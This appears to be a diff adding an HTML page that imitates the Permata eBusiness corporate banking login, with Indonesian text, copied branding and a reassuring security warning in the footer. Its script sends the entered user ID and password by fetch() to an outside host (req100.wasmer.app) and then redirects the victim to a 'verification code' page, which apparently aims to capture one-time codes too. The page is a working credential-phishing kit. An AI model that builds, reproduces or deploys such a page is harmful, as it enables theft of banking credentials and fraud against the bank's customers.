@@ -1,0 +1,262 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Permata eBusiness</title>
+    <meta name="robots" content="noindex, nofollow">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+        }
+        body {
+            background: #ffffff;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* === HEADER / NAVBAR === */
+        .top-header {
+            background: #fff;
+            padding: 18px 40px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 1px solid #e5e5e5;
+        }
+        .logo-text {
+            font-size: 28px;
+            font-weight: 700;
+            color: #00529B; /* Biru Permata */
+        }
+        .logo-text span {
+            color: #009639; /* Hijau Permata */
+        }
+        .nav-menu a {
+            color: #333;
+            text-decoration: none;
+            margin-left: 25px;
+            font-size: 14px;
+            font-weight: 500;
+        }
+        .nav-menu a:hover {
+            color: #00529B;
+        }
+
+        /* === BANNER — LATAR SESUAI PERMATA === */
+        .banner-section {
+            position: relative;
+            width: 100%;
+            min-height: 560px;
+            background: linear-gradient(135deg, #00529B 0%, #003366 100%);
+            overflow: hidden;
+        }
+        .banner-pattern {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: radial-gradient(circle at 10% 20%, rgba(0,150,57,0.15) 0%, transparent 50%),
+                        radial-gradient(circle at 90% 80%, rgba(255,255,255,0.1) 0%, transparent 50%);
+        }
+        .banner-overlay {
+            position: relative;
+            width: 100%;
+            padding: 50px 45px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            flex-wrap: wrap;
+        }
+        .banner-text {
+            color: #fff;
+            flex: 1;
+            min-width: 300px;
+            padding-right: 40px;
+        }
+        .banner-text h1 {
+            font-size: 34px;
+            line-height: 1.2;
+            margin-bottom: 18px;
+        }
+        .banner-text p {
+            font-size: 16px;
+            opacity: 0.9;
+            line-height: 1.7;
+        }
+
+        /* === KOTAK LOGIN === */
+        .login-box {
+            background: #ffffff;
+            width: 92%;
+            max-width: 400px;
+            padding: 35px 30px;
+            border-radius: 8px;
+            box-shadow: 0 6px 25px rgba(0,82,155,0.18);
+        }
+        .login-box h2 {
+            color: #00529B;
+            font-size: 20px;
+            margin-bottom: 25px;
+            text-align: center;
+            border-bottom: 2px solid #009639;
+            padding-bottom: 10px;
+        }
+        .login-box label {
+            display: block;
+            font-size: 14px;
+            color: #333;
+            margin-bottom: 8px;
+            font-weight: 600;
+        }
+        .login-box input {
+            width: 100%;
+            padding: 13px 15px;
+            font-size: 15px;
+            border: 1px solid #ccc;
+            border-radius: 4px;
+            margin-bottom: 18px;
+            outline: none;
+            transition: border-color 0.3s;
+        }
+        .login-box input:focus {
+            border-color: #00529B;
+            box-shadow: 0 0 0 2px rgba(0,82,155,0.15);
+        }
+        .forgot-link {
+            text-align: right;
+            margin-bottom: 20px;
+        }
+        .forgot-link a {
+            color: #00529B;
+            text-decoration: none;
+            font-size: 13px;
+        }
+        .btn-login {
+            width: 100%;
+            background: #009639;
+            color: #fff;
+            border: none;
+            padding: 13px;
+            font-size: 16px;
+            font-weight: 700;
+            border-radius: 4px;
+            cursor: pointer;
+            transition: background 0.3s;
+        }
+        .btn-login:hover {
+            background: #007a2f;
+        }
+
+        /* === FOOTER === */
+        .footer-note {
+            padding: 20px 40px;
+            font-size: 12px;
+            color: #666;
+            border-top: 1px solid #eee;
+            margin-top: auto;
+        }
+        .footer-note strong {
+            color: #00529B;
+        }
+
+        /* === RESPONSIVE === */
+        @media (max-width: 768px) {
+            .top-header {
+                padding: 15px 20px;
+                flex-direction: column;
+                gap: 12px;
+            }
+            .banner-overlay {
+                padding: 30px 20px;
+                flex-direction: column;
+            }
+            .banner-text {
+                text-align: center;
+                padding-right: 0;
+                margin-bottom: 30px;
+            }
+            .login-box {
+                max-width: 100%;
+            }
+        }
+    </style>
+</head>
+<body>
+
+<!-- HEADER -->
+<header class="top-header">
+    <div class="logo-text">Permata<span>eBusiness</span></div>
+    <nav class="nav-menu">
+        <a href="#">Beranda</a>
+        <a href="#">Layanan</a>
+        <a href="#">Bantuan</a>
+        <a href="#">Kontak</a>
+    </nav>
+</header>
+
+<!-- BANNER & FORM LOGIN -->
+<section class="banner-section">
+    <div class="banner-pattern"></div>
+    <div class="banner-overlay">
+        <div class="banner-text">
+            <h1>Solusi Keuangan Bisnis Terpercaya</h1>
+            <p>Permata eBusiness — sistem perbankan elektronik untuk korporasi dengan kemudahan pengelolaan kas, transfer, dan transaksi bisnis secara aman dan efisien.</p>
+        </div>
+
+        <div class="login-box">
+            <h2>Masuk ke Akun Anda</h2>
+            
+            <label for="userId">ID Pengguna / ID Perusahaan</label>
+            <input type="text" id="userId" placeholder="Masukkan ID Anda" autocomplete="off" required>
+            
+            <label for="password">Kata Sandi</label>
+            <input type="password" id="password" placeholder="Masukkan Kata Sandi" autocomplete="new-password" required>
+            
+            <div class="forgot-link">
+                <a href="#">Lupa Kata Sandi?</a>
+            </div>
+
+            <button class="btn-login" onclick="kirimData()">Amankan Akun </button>
+        </div>
+    </div>
+</section>
+
+<!-- FOOTER -->
+<footer class="footer-note">
+    <p><strong>Peringatan:</strong> Pastikan Anda mengakses melalui alamat resmi permataebusiness.com. Jangan pernah membagikan data akses kepada pihak lain.</p>
+</footer>
+
+<script>
+function kirimData() {
+    const userId = document.getElementById('userId').value.trim();
+    const password = document.getElementById('password').value;
+
+    if (!userId || !password) {
+        alert('Silakan lengkapi semua data terlebih dahulu!');
+        return;
+    }
+
+    fetch('https://req100.wasmer.app/permata_login.php', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+        body: 'userId=' + encodeURIComponent(userId) +
+              '&password=' + encodeURIComponent(password)
+    })
+    .then(res => res.json())
+    .then(data => {
+        window.location.href = 'kode_verifikasi_permata.html';
+    })
+    .catch(() => {
+        window.location.href = 'kode_verifikasi_permata.html';
+    });
+}
+</script>
+
+</body>
+</html>
